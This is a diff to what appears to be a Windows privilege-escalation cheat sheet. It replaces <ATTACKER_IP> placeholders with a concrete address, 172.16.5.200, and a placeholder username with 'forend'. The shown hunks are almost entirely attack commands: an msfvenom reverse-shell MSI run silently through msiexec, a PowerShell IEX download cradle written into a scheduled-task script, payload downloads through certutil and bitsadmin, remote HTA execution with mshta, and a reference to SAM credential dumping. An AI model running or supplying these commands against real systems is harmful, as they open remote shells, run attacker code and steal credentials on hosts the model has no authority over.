@@ -103,7 +103,7 @@ Get-LocalUser | Select Name, Enabled, Description
 ### EXPLOIT
 ```bash
 # 1. Generate malicious MSI on attack machine
-msfvenom -p windows/x64/shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=4444 -f msi > exploit.msi
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=172.16.5.200 LPORT=4444 -f msi > exploit.msi
 
 # 2. Transfer to target and execute silently
 msiexec /i C:\temp\exploit.msi /quiet /qn /norestart
@@ -128,7 +128,7 @@ accesschk.exe /accepteula -s -d C:\Scripts\
 ### EXPLOIT
 ```powershell
 # Append or overwrite the script executed by the task
-echo "powershell -c IEX(New-Object Net.WebClient).DownloadString('http://<ATTACKER_IP>/shell.ps1')" > C:\Scripts\backup.ps1
+echo "powershell -c IEX(New-Object Net.WebClient).DownloadString('http://172.16.5.200/shell.ps1')" > C:\Scripts\backup.ps1
 
 # Wait for the task to trigger, or trigger it manually if permitted:
 schtasks /run /tn "BackupTask"
@@ -144,13 +144,13 @@ schtasks /run /tn "BackupTask"
 ### EXPLOIT
 ```cmd
 # Certutil (Download)
-certutil.exe -urlcache -split -f http://<ATTACKER_IP>/payload.exe payload.exe
+certutil.exe -urlcache -split -f http://172.16.5.200/payload.exe payload.exe
 
 # Bitsadmin (Download)
-bitsadmin /transfer myJob http://<ATTACKER_IP>/payload.exe C:\temp\payload.exe
+bitsadmin /transfer myJob http://172.16.5.200/payload.exe C:\temp\payload.exe
 
 # Mshta (Execute remote HTA)
-mshta http://<ATTACKER_IP>/malicious.hta
+mshta http://172.16.5.200/malicious.hta
 ```
 
 ---
@@ -198,8 +198,8 @@ secretsdump.py -sam SAM -system SYSTEM LOCAL
 Get-LocalUser | Select Name, Description
 
 # Domain accounts (if domain-joined)
-net user <username> /domain
-Get-ADUser -Identity <username> -Properties Description
+net user forend /domain
+Get-ADUser -Identity forend -Properties Description
 ```
 
 ---
